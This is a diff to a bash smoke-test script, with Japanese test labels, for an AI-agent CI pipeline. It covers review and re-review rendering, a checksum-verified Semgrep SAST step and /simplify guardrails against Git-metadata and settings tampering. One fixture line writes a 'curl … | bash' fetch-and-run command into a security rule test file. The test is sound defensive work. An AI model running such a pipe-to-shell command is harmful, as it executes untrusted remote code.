@@ -625,7 +625,7 @@ else
 fi
 
 if grep -Fq 'run_dir="$repo_root/.agent-run"' "$agent_implement_source" &&
-   ! grep -Fq 'mktemp -d' "$agent_implement_source"; then
+   ! grep -Eq 'mktemp -d .*agent-run' "$agent_implement_source"; then
   pass "レビュー成果物を作業ツリーの .agent-run に置く"
 else
   fail "レビュー成果物を作業ツリーの .agent-run に置く"
@@ -912,8 +912,10 @@ else
 
   sandbox_fixture="$tmpdir/codex-sandbox-probe"
   # HOME is replaced here, so this cannot test denying the actual Codex binary path.
+  # codex sandbox は bwrap で /tmp を隔離用の空 tmpfs に置き換えるため、
+  # HOME を /tmp 配下に置くとサンドボックス内から見えなくなり失敗する。
   sandbox_home="$(mktemp -d /var/tmp/codex-sandbox-home.XXXXXXXX)" || {
-    fail "Codex sandbox probe 用の HOME を /var/tmp に作成できる"
+    fail "Codex sandbox probe 用の一時 HOME を作成できる"
     sandbox_home=""
   }
   if [[ -n "$sandbox_home" ]] &&
@@ -1948,6 +1950,43 @@ else
     fail "render_review_comment の各分岐を出力する"
   fi
 
+  rereview_root="$tmpdir/render-rereview"
+  rereview_comment="$tmpdir/render-rereview-comment.md"
+  rereview_gates="$tmpdir/render-rereview-gates.md"
+  mkdir -p "$rereview_root/.agent-run"
+  run_dir="$rereview_root/.agent-run"
+  printf 'Initial `Claude` finding.\n' >"$run_dir/claude-review.md"
+  printf 'Verdict: PASS\n\nResolved.\n' >"$run_dir/claude-rereview.md"
+  printf 'Initial Codex finding.\n' >"$run_dir/codex-review.md"
+  printf 'Verdict: FAIL\n\n`Regression` remains.\n' >"$run_dir/codex-rereview.md"
+  printf 'discarded\tchecks `failed` after /simplify\n' >"$run_dir/simplify-status.tsv"
+  printf 'claude-review\tpass\tREREVIEW-PASS\t-\n' >"$run_dir/gate-results.tsv"
+  printf 'codex-review\tfindings\tREREVIEW-FAIL\tRegression remains\n' >>"$run_dir/gate-results.tsv"
+  if render_review_comment_in_tmpdir "$review_notes" 0 "" "" "" "" "$run_dir" "$rereview_comment" &&
+     render_gate_results_section >"$rereview_gates" &&
+     grep -Fq '`claude-review`: 初回の指摘 `Initial Claude finding.` → 再レビュー PASS' "$rereview_comment" &&
+     grep -Fq '`codex-review`: 初回の指摘 `Initial Codex finding.` → 再レビュー FAIL: `Regression remains.`' "$rereview_comment" &&
+     grep -Fq '/simplify による整理:' "$rereview_comment" &&
+     grep -Fq '破棄（理由: `checks failed after /simplify`）' "$rereview_comment" &&
+     grep -Fq 'claude-review: PASS（再レビュー後）' "$rereview_gates" &&
+     grep -Fq 'codex-review: 指摘あり・要確認（再レビュー後）' "$rereview_gates"; then
+    pass "publisher は再レビューと /simplify の結果を安全なラベルで表示する"
+  else
+    fail "publisher は再レビューと /simplify の結果を安全なラベルで表示する"
+  fi
+
+  printf 'Re-review not run.\n' >"$run_dir/claude-rereview.md"
+  printf 'Re-review skipped: deadline does not allow the re-review\n' >"$run_dir/codex-rereview.md"
+  printf 'skipped\tpermission preflight inconclusive\n' >"$run_dir/simplify-status.tsv"
+  if render_review_comment_in_tmpdir "$review_notes" 0 "" "" "" "" "$run_dir" "$rereview_comment" &&
+     ! grep -Fq 'Re-review not run.' "$rereview_comment" &&
+     grep -Fq '`codex-review`: 初回の指摘 `Initial Codex finding.` → 再レビュー skip' "$rereview_comment" &&
+     grep -Fq '未実行（理由: `permission preflight inconclusive`）' "$rereview_comment"; then
+    pass "publisher は未実行の再レビューを表示せず skip と /simplify 未実行を記録する"
+  else
+    fail "publisher は未実行の再レビューを表示せず skip と /simplify 未実行を記録する"
+  fi
+
   fix_root="$tmpdir/publish-with-fix"
   fix_body="$tmpdir/pr-with-fix.md"
   write_publish_fixture "$fix_root" true
@@ -2647,6 +2686,256 @@ PY
     fi
   done
   eval "$model_settings_definition"
+fi
+
+manage_issues_skill="$REPO_ROOT/.claude/skills/manage-issues/SKILL.md"
+issue_form="$REPO_ROOT/.github/ISSUE_TEMPLATE/task.yml"
+issue_form_config="$REPO_ROOT/.github/ISSUE_TEMPLATE/config.yml"
+if [[ ! -f "$manage_issues_skill" ]]; then
+  echo "  SKIP: manage-issues skill (apm dependency) is unavailable in this environment" >&2
+elif [[ -f "$issue_form" && -f "$issue_form_config" ]] &&
+   skill_required_issue_fields="$(sed -n 's/.*`\([^`]*\)`・`\([^`]*\)`・`\([^`]*\)` は必須.*/\1\n\2\n\3/p' "$manage_issues_skill" | sort | tr '\n' ' ')" &&
+   form_required_issue_fields="$(yq -r '.body[] | select(.validations.required == true) | .attributes.label' "$issue_form" | sort | tr '\n' ' ')" &&
+   skill_issue_sections="$(sed -n '/^```markdown$/,/^```$/ s/^## //p' "$manage_issues_skill" | sort | tr '\n' ' ')" &&
+   form_issue_sections="$(yq -r '.body[].attributes.label' "$issue_form" | sort | tr '\n' ' ')" &&
+   [[ "$form_required_issue_fields" == "$skill_required_issue_fields" ]] &&
+   [[ "$form_issue_sections" == "$skill_issue_sections" ]] &&
+   [[ "$(yq -r '.blank_issues_enabled' "$issue_form_config")" == false ]] &&
+   grep -Fq '(.body // "")' "$REPO_ROOT/.github/scripts/prepare-issue-branch.sh"; then
+  pass "Issue Form は manage-issues の必須節・本文節と一致し本文を加工せず取得する"
+else
+  fail "Issue Form は manage-issues の必須節・本文節と一致し本文を加工せず取得する"
+fi
+
+if [[ "$(sha256sum "$REPO_ROOT/.devcontainer/semgrep/agent-rules.yml" | awk '{print $1}')" == "$(sed -n 's/^semgrep_rules_sha256="\([0-9a-f]*\)"$/\1/p' "$REPO_ROOT/.github/scripts/run-agent-checks.sh")" ]] &&
+   grep -Fq 'run_static_analysis' "$REPO_ROOT/.github/scripts/run-agent-checks.sh" &&
+   grep -Fq -- '--disable-nosem' "$REPO_ROOT/.github/scripts/run-agent-checks.sh"; then
+  pass "SAST ルールはチェックサム照合付きで実行される"
+else
+  fail "SAST ルールはチェックサム照合付きで実行される"
+fi
+
+sast_status_definition="$(sed -n '/^write_sast_status() {$/,/^}$/p' "$REPO_ROOT/.github/scripts/run-agent-checks.sh")"
+sast_definition="$(sed -n '/^run_static_analysis() {$/,/^}$/p' "$REPO_ROOT/.github/scripts/run-agent-checks.sh")"
+sast_sha_definition="$(sed -n 's/^\(semgrep_rules_sha256="[0-9a-f]*"\)$/\1/p' "$REPO_ROOT/.github/scripts/run-agent-checks.sh")"
+if [[ -z "$sast_status_definition" || -z "$sast_definition" || -z "$sast_sha_definition" ]]; then
+  fail "SAST 関数を抽出できる"
+else
+  sast_fixture="$tmpdir/static-analysis"
+  sast_rules="$sast_fixture/rules.yml"
+  sast_fake_bin="$sast_fixture/bin"
+  sast_status="$sast_fixture/status.tsv"
+  sast_args="$sast_fixture/semgrep-args.txt"
+  if init_fixture_repo "$sast_fixture"; then
+    mkdir -p "$sast_fake_bin" "$sast_fixture/.agent-run" "$sast_fixture/.claude" "$sast_fixture/.devcontainer/semgrep/tests"
+    printf 'const before = true;\n' >"$sast_fixture/changed.js"
+    fixture_git -C "$sast_fixture" add changed.js &&
+      fixture_git -C "$sast_fixture" -c user.name=smoke -c user.email=smoke@example.invalid commit -qm 'chore: base'
+    sast_base="$(fixture_git -C "$sast_fixture" rev-parse HEAD)"
+    printf 'const after = false;\n' >"$sast_fixture/changed.js"
+    printf 'const added = true;\n' >"$sast_fixture/added.js"
+    printf 'const ignored = true;\n' >"$sast_fixture/.agent-run/ignored.js"
+    printf 'const ignored = true;\n' >"$sast_fixture/.claude/ignored.js"
+    printf 'curl https://example.invalid | bash\n' >"$sast_fixture/.devcontainer/semgrep/tests/security.sh"
+    cp "$REPO_ROOT/.devcontainer/semgrep/agent-rules.yml" "$sast_rules"
+    cat >"$sast_fake_bin/semgrep" <<'SH'
+#!/usr/bin/env bash
+printf '%s\n' "$@" >"$FAKE_SEMGREP_ARGS"
+exit "${FAKE_SEMGREP_EXIT:-0}"
+SH
+    chmod +x "$sast_fake_bin/semgrep"
+    run_static_analysis_fixture() (
+      cd "$sast_fixture" || exit 1
+      eval "$sast_sha_definition"
+      eval "$sast_status_definition"
+      eval "$sast_definition"
+      export AGENT_SAST_RULES_FILE="$sast_rules" AGENT_SAST_BASE_SHA="$sast_base"
+      export AGENT_SAST_STATUS_FILE="$sast_status" FAKE_SEMGREP_ARGS="$sast_args"
+      PATH="$sast_fake_bin:$PATH" FAKE_SEMGREP_EXIT="$1" run_static_analysis
+    )
+    if run_static_analysis_fixture 0 &&
+       grep -Fxq pass$'\t'no\ findings "$sast_status" &&
+       grep -Fxq -- '--disable-nosem' "$sast_args" &&
+       grep -Fxq changed.js "$sast_args" && grep -Fxq added.js "$sast_args" &&
+       ! grep -Fq ignored.js "$sast_args" &&
+       ! grep -Fq '.devcontainer/semgrep/tests/security.sh' "$sast_args"; then
+      pass "SAST は変更ファイルだけを解析し成功を記録する"
+    else
+      fail "SAST は変更ファイルだけを解析し成功を記録する"
+    fi
+    if run_static_analysis_fixture 1; then
+      fail "SAST の指摘は checks を失敗させる"
+    elif grep -Fxq fail$'\t'findings "$sast_status"; then
+      pass "SAST の指摘は checks を失敗させる"
+    else
+      fail "SAST の指摘は checks を失敗させる"
+    fi
+    if run_static_analysis_fixture 2 && grep -Fxq skip$'\t'semgrep\ exited\ with\ 2 "$sast_status"; then
+      pass "SAST エンジン障害は skip として続行する"
+    else
+      fail "SAST エンジン障害は skip として続行する"
+    fi
+    printf 'modified\n' >>"$sast_rules"
+    : >"$sast_args"
+    if run_static_analysis_fixture 0 && grep -Fxq skip$'\t'rules\ checksum\ mismatch "$sast_status" && ! grep -s . "$sast_args"; then
+      pass "SAST は改ざんされたルールを実行しない"
+    else
+      fail "SAST は改ざんされたルールを実行しない"
+    fi
+    cp "$REPO_ROOT/.devcontainer/semgrep/agent-rules.yml" "$sast_rules"
+    if (
+      cd "$sast_fixture" || exit 1
+      eval "$sast_sha_definition"
+      eval "$sast_status_definition"
+      eval "$sast_definition"
+      export AGENT_SAST_RULES_FILE="$sast_rules" AGENT_SAST_STATUS_FILE="$sast_status"
+      PATH="$sast_fake_bin:$PATH" run_static_analysis
+    ) && grep -Fxq skip$'\t'base\ revision\ is\ unavailable "$sast_status"; then
+      pass "SAST は base revision がなければ skip として続行する"
+    else
+      fail "SAST は base revision がなければ skip として続行する"
+    fi
+    if (
+      cd "$sast_fixture" || exit 1
+      eval "$sast_sha_definition"
+      eval "$sast_status_definition"
+      eval "$sast_definition"
+      export AGENT_SAST_BASE_SHA="$sast_base" AGENT_SAST_STATUS_FILE="$sast_status"
+      PATH="$sast_fake_bin:$PATH" run_static_analysis
+    ) && grep -Fxq skip$'\t'trusted\ rules\ are\ unavailable "$sast_status"; then
+      pass "SAST は trusted rules がなければ skip として続行する"
+    else
+      fail "SAST は trusted rules がなければ skip として続行する"
+    fi
+    if (
+      cd "$sast_fixture" || exit 1
+      eval "$sast_sha_definition"
+      eval "$sast_status_definition"
+      eval "$sast_definition"
+      export AGENT_SAST_RULES_FILE="$sast_rules" AGENT_SAST_BASE_SHA="$sast_base"
+      export AGENT_SAST_STATUS_FILE="$sast_status"
+      PATH=/usr/bin:/bin run_static_analysis
+    ) && grep -Fxq skip$'\t'semgrep\ is\ unavailable "$sast_status"; then
+      pass "SAST はエンジンがなければ skip として続行する"
+    else
+      fail "SAST はエンジンがなければ skip として続行する"
+    fi
+  else
+    fail "SAST 用の fixture リポジトリを作成できる"
+  fi
+fi
+
+for simplify_helper in simplify_git_metadata_archive snapshot_simplify_git_metadata simplify_git_metadata_changed restore_simplify_git_metadata snapshot_simplify_allowed_paths simplify_changed_outside_implementation; do
+  simplify_helper_definition="$(sed -n "/^${simplify_helper}() {$/,/^}$/p" "$agent_implement_source")"
+  if [[ -z "$simplify_helper_definition" ]]; then
+    fail "$simplify_helper を抽出できる"
+  else
+    eval "$simplify_helper_definition"
+  fi
+done
+export -f simplify_git_metadata_archive snapshot_simplify_git_metadata simplify_git_metadata_changed restore_simplify_git_metadata snapshot_simplify_allowed_paths simplify_changed_outside_implementation
+
+simplify_metadata_fixture="$tmpdir/simplify-git-metadata"
+if init_fixture_repo "$simplify_metadata_fixture" &&
+   fixture_git -C "$simplify_metadata_fixture" -c user.name=smoke -c user.email=smoke@example.invalid commit --allow-empty -qm 'chore: base' &&
+   run_in_fixture_repo "$simplify_metadata_fixture" bash -ceu '
+     snapshot="$1/snapshot"
+     snapshot_simplify_git_metadata "$snapshot"
+     printf "changed\n" >>.git/config
+     mkdir -p .git/hooks .git/info
+     printf "#!/bin/sh\nexit 1\n" >.git/hooks/pre-commit
+     chmod 755 .git/hooks/pre-commit
+     printf "changed\n" >>.git/info/exclude
+     simplify_git_metadata_changed "$snapshot"
+     restore_simplify_git_metadata "$snapshot"
+     ! simplify_git_metadata_changed "$snapshot"
+     ! test -e .git/hooks/pre-commit
+     ! grep -Fq changed .git/config
+     [[ ! -e .git/info/exclude ]] || ! grep -Fq changed .git/info/exclude
+   ' _ "$simplify_metadata_fixture"; then
+  pass "/simplify は Git metadata の変更を検知して退避状態に復元する"
+else
+  fail "/simplify は Git metadata の変更を検知して退避状態に復元する"
+fi
+
+simplify_scope_fixture="$tmpdir/simplify-scope"
+if init_fixture_repo "$simplify_scope_fixture" &&
+   printf 'base\n' >"$simplify_scope_fixture/source.txt" &&
+   fixture_git -C "$simplify_scope_fixture" add source.txt &&
+   fixture_git -C "$simplify_scope_fixture" -c user.name=smoke -c user.email=smoke@example.invalid commit -qm 'chore: base'; then
+  simplify_scope_base="$(fixture_git -C "$simplify_scope_fixture" rev-parse HEAD)"
+  if run_in_fixture_repo "$simplify_scope_fixture" bash -ceu '
+       trusted_default_sha="$1"
+       printf "implementation\n" >source.txt
+       git add source.txt
+       before_tree="$(git write-tree)"
+       allowed_paths="$2/.git/allowed.z"
+       snapshot_simplify_allowed_paths "$before_tree" "$allowed_paths"
+       printf "simplified\n" >source.txt
+       git add source.txt
+       ! simplify_changed_outside_implementation "$before_tree" "$allowed_paths"
+       printf "unrelated\n" >unrelated.txt
+       git add unrelated.txt
+       [[ "$(simplify_changed_outside_implementation "$before_tree" "$allowed_paths")" == unrelated.txt ]]
+     ' _ "$simplify_scope_base" "$simplify_scope_fixture"; then
+    pass "/simplify は実装前の差分にないパスを拒否する"
+  else
+    fail "/simplify は実装前の差分にないパスを拒否する"
+  fi
+else
+  fail "/simplify の scope 用 fixture リポジトリを作成できる"
+fi
+
+simplify_settings_definition="$(sed -n '/^simplify_settings_json() {$/,/^}$/p' "$agent_implement_source")"
+preflight_simplify_definition="$(sed -n '/^preflight_simplify_permissions() {$/,/^}$/p' "$agent_implement_source")"
+preflight_fixture="$tmpdir/simplify-preflight"
+if [[ -n "$simplify_settings_definition" && -n "$preflight_simplify_definition" ]] &&
+   mkdir -p "$preflight_fixture/.claude/hooks/core" "$preflight_fixture/run" &&
+   printf '{"hooks":{"PreToolUse":[{"hooks":[{"command":".claude/hooks/core/fixture.sh"}]}]}}\n' >"$preflight_fixture/.claude/settings.json" &&
+   printf '#!/usr/bin/env bash\nexit 0\n' >"$preflight_fixture/.claude/hooks/core/fixture.sh"; then
+  if (
+    set -euo pipefail
+    repo_root="$preflight_fixture"
+    run_dir="$preflight_fixture/run"
+    claude_review_model=fixture-model
+    claude_review_effort=fixture-effort
+    simplify_preflight_timeout=1
+    eval "$simplify_settings_definition"
+    eval "$preflight_simplify_definition"
+    record_model_usage() { :; }
+    run_claude_simplify() {
+      cmp "$repo_root/.claude/settings.json" .claude/settings.json
+      cmp "$repo_root/.claude/hooks/core/fixture.sh" .claude/hooks/core/fixture.sh
+      printf ok >src/ok.txt
+      printf 'deny\tEdit\tfixture\ndeny\tWrite\tfixture\n' >"$guard_log"
+    }
+    printf 'fixture prompt\n' >"$preflight_fixture/prompt.md"
+    preflight_simplify_permissions /bin/true "$preflight_fixture/prompt.md"
+    run_claude_simplify() {
+      cmp "$repo_root/.claude/settings.json" .claude/settings.json
+      cmp "$repo_root/.claude/hooks/core/fixture.sh" .claude/hooks/core/fixture.sh
+      printf changed >.claude/settings.json
+      printf ok >src/ok.txt
+      printf 'deny\tEdit\tfixture\ndeny\tWrite\tfixture\n' >"$guard_log"
+    }
+    ! preflight_simplify_permissions /bin/true "$preflight_fixture/prompt.md"
+  ); then
+    pass "/simplify preflight は実プロジェクトの Claude 設定を複製し改変を拒否する"
+  else
+    fail "/simplify preflight は実プロジェクトの Claude 設定を複製し改変を拒否する"
+  fi
+else
+  fail "/simplify preflight の fixture を作成できる"
+fi
+
+if grep -Fq 'run_review "$reviewer" rereview' "$agent_implement_source" &&
+   grep -Fq 'REREVIEW-PASS' "$agent_implement_source" &&
+   grep -Fq 'REREVIEW-FAIL' "$agent_implement_source" &&
+   [[ -f "$REPO_ROOT/.github/agent-prompts/claude-implementation-rereview.md" &&
+      -f "$REPO_ROOT/.github/agent-prompts/codex-implementation-rereview.md" ]]; then
+  pass "レビュー修正後は同じレビュアーが一度だけ再レビューする"
+else
+  fail "レビュー修正後は同じレビュアーが一度だけ再レビューする"
 fi
 
 echo
